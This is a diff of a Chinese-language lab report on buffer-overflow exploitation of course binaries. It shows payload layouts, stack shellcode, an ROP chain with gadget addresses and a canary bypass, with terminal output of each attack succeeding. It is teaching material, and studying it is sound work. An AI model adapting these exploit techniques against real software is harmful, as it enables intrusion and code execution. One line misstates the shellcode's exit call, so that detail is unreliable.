@@ -80,13 +80,18 @@ python3 -c &quot;print(&#x27;A&#x27;*32)&quot; | ./dark-calc</code></pre>
 <pre><code>Enter an expression (length up to 15):
 Executing: echo $((AAAAAAAAAAAAAAA))
 0</code></pre>
-<p>程序正常打印结果并继续运行，最终以退出码 0 结束，<strong>没有任何报错</strong>。</p>
+<p>程序正常打印结果，然后回到循环开头再次提示输入，<strong>没有任何报错</strong>。（若输入到此就结束（EOF），第二次 <code>gets</code> 会返回 <code>NULL</code>，程序会打印 <code>42_is_The_Ànswer</code> 并以退出码 0 退出。）</p>
 <p>原因：20 个 <code>A</code> 加末尾 <code>\0</code> 共 21 字节，写入范围是 <code>[rbp-0x10, rbp+0x4]</code>。它覆盖了 <code>expression</code> 的全部 16 字节，并淹没了保存的 <code>rbp</code>（<code>[rbp]</code>）的<strong>低 5 个字节</strong>，但<strong>没有碰到 <code>[rbp+8]</code> 处的返回地址</strong>。<code>leave</code> 只是把被写坏的 <code>rbp</code> 弹出到寄存器里，而 <code>main</code> 在 <code>input</code> 返回后并不使用 <code>rbp</code> 去访问内存（它只做 <code>mov eax,0</code> 和 <code>call eval</code>），所以这个&quot;坏值&quot;一直没有被用到，程序看起来一切正常。</p>
+<figure><img src="figs/fig-2-1.png" alt="图 2-1 输入 20 个字符：程序不报错"/><figcaption>图 2-1 输入 20 个字符：程序不报错</figcaption></figure>
 <h3>2.2 输入 32 个字符：程序崩溃</h3>
-<pre><code>Enter an expression (length up to 15):
-Segmentation fault (core dumped)</code></pre>
+<pre><code>$ ./dark-calc
+Enter an expression (length up to 15):
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA          &lt;- 手敲的 32 个 A（终端回显）
+段错误 (核心已转储)</code></pre>
+<p>（那行 <code>A</code> 是终端把你敲进去的字符原样回显出来的；<code>gets</code> 不限制长度，你敲多少它收多少。）</p>
 <p>程序在 <code>input</code> 返回时崩溃，退出码 139（即 128 + 11，11 是 <code>SIGSEGV</code>）。</p>
 <p>原因：32 个 <code>A</code> 加 <code>\0</code> 共 33 字节，写入范围是 <code>[rbp-0x10, rbp+0x11]</code>，其中第 25～32 个字节（相对缓冲区偏移 24～31）正好落在 <code>[rbp+8]</code>，把返回地址改写成了 <code>0x4141414141414141</code>（8 个 <code>A</code> 的 ASCII 码）。<code>input</code> 执行 <code>ret</code> 时把这个值弹进 <code>rip</code>，CPU 试图从 <code>0x4141414141414141</code> 取指令，该地址不在进程的地址空间内，于是触发段错误。</p>
+<figure><img src="figs/fig-2-2.png" alt="图 2-2 输入 32 个字符：段错误"/><figcaption>图 2-2 输入 32 个字符：段错误</figcaption></figure>
 <h3>2.3 用 GDB 观察超量数据写到了哪里</h3>
 <p>在 GDB 中于 <code>input</code> 的 <code>leave</code> 指令（<code>0x4019d5</code>）处下断点，用 32 个 <code>A</code> 作为输入，此时 <code>gets</code> 已执行完，查看 <code>[rbp-0x10]</code> 起的内存：</p>
 <pre><code>(gdb) x/6gx $rbp-0x10
@@ -125,6 +130,7 @@ Segmentation fault (core dumped)</code></pre>
 <h3>3.3 攻击设计</h3>
 <p>结合第 2 章的结论（缓冲区到返回地址的距离是 <code>0x18</code>），payload 分为四段：</p>
 <table><thead><tr><th>偏移</th><th>长度</th><th>内容</th><th>作用</th></tr></thead><tbody><tr><td>0x00</td><td>10</td><td><code>./malware\0</code></td><td>被 <code>strcpy</code> 复制进 <code>command_buf</code></td></tr><tr><td>0x0a</td><td>6</td><td><code>AAAAAA</code></td><td>补齐到返回地址</td></tr><tr><td>0x10</td><td>8</td><td><code>0x721000800fe8</code></td><td>覆盖 saved rbp，指向返回地址槽本身</td></tr><tr><td>0x18</td><td>8</td><td><code>0x401a6b</code></td><td>覆盖返回地址 → <code>mov edi, command_buf; call system</code></td></tr><tr><td>0x20</td><td>8</td><td><code>0x401880</code></td><td><code>exit@plt</code>，让 <code>eval()</code> 返回时干净退出</td></tr></tbody></table>
+<figure><img src="figs/fig-3-1.png" alt="图 3-1 payload.py 生成的 40 个字节"/><figcaption>图 3-1 payload.py 生成的 40 个字节</figcaption></figure>
 <p>第二段的 <code>0x401a6b</code> 是关键：它不是函数的开头，而是 <code>eval()</code> 中间一条普通指令，跳过它并不会破坏任何前提——<code>command_buf</code> 已经被 <code>strcpy</code> 填好了。</p>
 <p>第四段用了一点技巧：被跳过的 <code>eval()</code> 结尾还有一次 <code>leave; ret</code>，此时 <code>rbp</code> 仍指向 <code>input</code> 的栈帧。我们把 saved rbp 改成“返回地址槽”的地址，<code>leave</code> 就会把 <code>rsp</code> 挪到那里，紧接着的 <code>ret</code> 正好弹出我们放在偏移 0x20 的 <code>exit@plt</code>，程序于是<strong>干净退出而不是崩溃</strong>。</p>
 <blockquote>为什么不用“自己拼一条完整 ROP 链”的写法？因为这块栈的顶部 <code>0x721000801000</code> 被 <code>init_fixed_stack()</code> 用 <code>mprotect</code> 设成了 guard page（<code>PROT_NONE</code>），缓冲区往上<strong>只有 48 字节</strong>可写，容不下长链。这也是实验手册提示“可写空间有限”的原因。</blockquote>
@@ -146,6 +152,7 @@ systemd,1 --system --deserialize=108 splash
 ### You have successfully detonated the bomb! Congratulations! ###
 
 exit=16</code></pre>
+<figure><img src="figs/fig-3-2.png" alt="图 3-2 攻击结果：进程树与炸弹输出"/><figcaption>图 3-2 攻击结果：进程树与炸弹输出</figcaption></figure>
 <p><code>pstree</code> 的输出就是最直接的证据：<code>dark-calc</code> 通过 <code>sh -c ./malware</code> 拉起 <code>malware</code>，进程树上 <code>dark-calc</code> 确实是它的祖先，所以脚本判定“引爆成功”。</p>
 <p>（退出码 16 是 <code>exit@plt</code> 被调用时 <code>rdi</code> 里的残留值，不影响结果；关键是进程正常结束、没有段错误。）</p>
 <h3>3.5 小结</h3>
@@ -204,6 +211,7 @@ exit=16</code></pre>
 0x721000800ff0    b8 3c 00 00 00        mov  eax, 60
 0x721000800ff5    31 ff                 xor  edi, edi
 0x721000800ff7    0f 05                 syscall             ; exit(0)</code></pre>
+<figure><img src="figs/fig-5-1.png" alt="图 5-1 payload_dark.py 生成的 41 字节"/><figcaption>图 5-1 payload_dark.py 生成的 41 字节</figcaption></figure>
 <p>这里有一个坑值得记录：<code>grade_eval</code> 的 prologue 里有 <code>sub rsp, 0x10</code> 和 <code>mov dword ptr [rbp-4], edi</code>，后者会写 4 个字节到 <code>0x721000800fdc</code>。如果 <code>call</code> 之后紧接着就写退出代码，这段代码会被 <code>grade_eval</code> 自己抹掉。所以 shellcode 用一条 <code>jmp +0x14</code> 跳过这 16 字节，把退出代码放到返回地址槽上方（<code>0x...ff0</code>），那里 <code>grade_eval</code> 不会碰。</p>
 <h3>5.3 实验结果</h3>
 <pre><code>$ cd attack &amp;&amp; python3 ../payload_dark.py | ./dark-calc
@@ -211,6 +219,7 @@ Enter an expression (length up to 15):
 
  Hope A will be your grade!
 exit=0</code></pre>
+<figure><img src="figs/fig-5-2.png" alt="图 5-2 栈上 shellcode 执行结果"/><figcaption>图 5-2 栈上 shellcode 执行结果</figcaption></figure>
 <p>进程以退出码 0 正常结束——<code>syscall</code> 直接调用了 <code>exit(60)</code>，没有崩溃。</p>
 <h3>5.4 小结</h3>
 <p>栈空间执行的关键是“<strong>把数据变成代码</strong>”：我们写进缓冲区的字节本身没有任何意义，但当 <code>ret</code> 把 <code>rip</code> 指向缓冲区首地址时，CPU 就开始按指令逐条执行它们。</p>
@@ -240,6 +249,7 @@ exit=0</code></pre>
 <p>这就是有名的 <strong>“gadget 藏在指令中间”</strong>：x86-64 是变长指令集，任何字节都可能成为一条新指令的开头。</p>
 <h3>6.3 构造 ROP 链</h3>
 <table><thead><tr><th>栈上偏移</th><th>值</th><th>作用</th></tr></thead><tbody><tr><td>0x00 – 0x17</td><td><code>A</code> × 24</td><td>填充 <code>expression</code> + saved rbp</td></tr><tr><td>0x18</td><td><code>0x401a34</code></td><td><code>ret</code>（仅用于栈对齐）</td></tr><tr><td>0x20</td><td><code>0x401a33</code></td><td><code>pop rdi; ret</code></td></tr><tr><td>0x28</td><td><code>4</code></td><td>→ <code>rdi = 4</code></td></tr><tr><td>0x30</td><td><code>0x401978</code></td><td><code>grade_eval</code></td></tr><tr><td>0x38</td><td><code>0x4016e0</code></td><td><code>exit@plt</code></td></tr></tbody></table>
+<figure><img src="figs/fig-6-1.png" alt="图 6-1 ROP 链的 64 字节"/><figcaption>图 6-1 ROP 链的 64 字节</figcaption></figure>
 <p><strong>关于第一个 <code>ret</code></strong>：函数入口处 <code>rsp</code> 应当是 <code>16 字节对齐 + 8</code>（因为 <code>call</code> 会压入 8 字节返回地址）。我们通过 <code>ret</code> 直接跳进 <code>grade_eval</code> 时，<code>rsp</code> 是 16 字节对齐的，<code>grade_eval</code> 内部的 <code>printf</code> 会用到 <code>movaps</code> 对齐访问，栈不对齐就会崩在 libc 里。因此在链首多放一个 <code>ret</code> gadget，相当于“空跳一次”，把 <code>rsp</code> 额外抬高 8 字节，问题就解决了。</p>
 <p>被 <code>grade_eval</code> 调用时 <code>rsp</code> 的对齐情况：</p>
 <pre><code>                                    rsp mod 16
@@ -253,6 +263,7 @@ Enter an expression (length up to 15):
 
  Hope A will be your grade!
 exit=16</code></pre>
+<figure><img src="figs/fig-6-2.png" alt="图 6-2 ROP 攻击结果"/><figcaption>图 6-2 ROP 攻击结果</figcaption></figure>
 <p>整个过程中<strong>栈上没有任何一个字节被执行</strong>，所有指令都来自 <code>dark-calc-nx</code> 自己的 <code>.text</code> 段，栈只是被当作“返回地址的传送带”。栈地址每次运行都不同也没关系——我们只依赖 <code>0x401xxx</code> 这些固定地址。</p>
 <hr/>
 <h2>7 任务四：绕过 Canary（20 分）</h2>
@@ -282,11 +293,13 @@ exit=16</code></pre>
 <pre><code>目的地址 = &amp;logMsg + len = (rbp - 0xa0) + 0xa8 = rbp + 8   &lt;= 正好是返回地址</code></pre>
 <p>于是 <code>memcpy</code> 会把 <code>expression</code> 的前 128 字节（我们完全控制）写到 <code>rbp+8</code> 开始的返回地址区，而<strong>源数据根本不是从 canary 旁边经过的</strong>——它是一次“指针偏移”式的写入，天然跳过了 canary。</p>
 <table><thead><tr><th>偏移</th><th>长度</th><th>内容</th></tr></thead><tbody><tr><td>0x00</td><td>8</td><td><code>0x4018a4</code>（<code>ret</code>，栈对齐）</td></tr><tr><td>0x08</td><td>8</td><td><code>0x4018a3</code>（<code>pop rdi; ret</code>）</td></tr><tr><td>0x10</td><td>8</td><td><code>4</code></td></tr><tr><td>0x18</td><td>8</td><td><code>0x401677</code>（<code>grade_eval</code>）</td></tr><tr><td>0x20</td><td>8</td><td><code>0</code>（<code>grade_eval</code> 返回后无处可去，进程崩溃）</td></tr><tr><td>0x20 – 0xff</td><td>–</td><td><code>B</code> 填充</td></tr><tr><td>0x100</td><td>4</td><td><code>0xa8</code>（覆盖 <code>len</code>）</td></tr></tbody></table>
+<figure><img src="figs/fig-7-1.png" alt="图 7-1 payload_canary.py 的 260 字节"/><figcaption>图 7-1 payload_canary.py 的 260 字节</figcaption></figure>
 <h3>7.4 实验结果</h3>
 <pre><code>$ cd attack &amp;&amp; python3 ../payload_canary.py | ./dark-log
 Enter a log message:
 
  Hope A will be your grade!</code></pre>
+<figure><img src="figs/fig-7-2.png" alt="图 7-2 绕过 Canary 的攻击结果"/><figcaption>图 7-2 绕过 Canary 的攻击结果</figcaption></figure>
 <p>消息打印之后进程段错误退出——这是预期的：<code>grade_eval</code> 返回后链上已经没有下一个地址了，而且输出早已被 <code>grade_eval</code> 里的 <code>fflush(stdout)</code> 刷出。</p>
 <h3>7.5 思考：怎样重排局部变量才能防住这种攻击？</h3>
 <p>这次能绕过，本质原因是<strong>结构体把 <code>len</code> 放在了 canary 的下方</strong>，攻击者可以在不触碰 canary 的前提下改掉它，再借 <code>memcpy</code> 的指针运算“跳着写”。可以从三个层面修复：</p>
